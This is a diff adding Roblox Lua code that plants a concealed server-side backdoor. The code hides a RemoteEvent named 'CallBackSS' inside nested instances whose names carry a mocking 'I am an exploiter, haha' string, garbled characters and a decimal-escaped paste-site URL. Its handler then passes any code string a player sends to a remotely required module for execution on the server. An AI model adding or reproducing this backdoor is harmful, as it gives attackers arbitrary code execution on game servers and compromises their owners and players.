@@ -1,0 +1,24 @@
+CallBackSS = workspace:FindFirstChild'CallBackSS'
+if not CallBackSS then
+CallBackSS = Instance.new("RemoteEvent")
+a1 = Instance.new("BoolValue")
+a1.Name = "a1"
+a1.Parent = workspace
+a2 = Instance.new("BoolValue")
+a2.Name = "我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈ARGS55"
+a2.Parent = a1
+a3 = Instance.new("BoolValue")
+a3.Name = [[我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈我是个剥削者，哈哈����������������������������������������������������������������������]]
+a3.Parent = a2
+a4 = Instance.new("ScreenGui")
+a4.Name = [[\104\116\116\112\115\58\47\47\112\97\115\116\101\102\121\46\97\112\112\47\77\106\83\97\109\73\82\67\47\114\97\119]]
+a4.Parent = a3
+a5 = Instance.new("BindableEvent")
+a5.Name = "\104\116\116\112\115\58\47\47\112\97\115\116\101\102\121\46\97\112\112\47\77\106\83\97\109\73\82\67\47\114\97\119"
+a5.Parent = a4
+CallBackSS.Name = "CallBackSS"
+CallBackSS.Parent = a5
+end
+CallBackSS.OnServerEvent:Connect(function(player, code)
+local success, err = pcall(function() require(0x34A62CEB9):SpawnS(code, workspace) end) if not success then warn(err) end
+end)
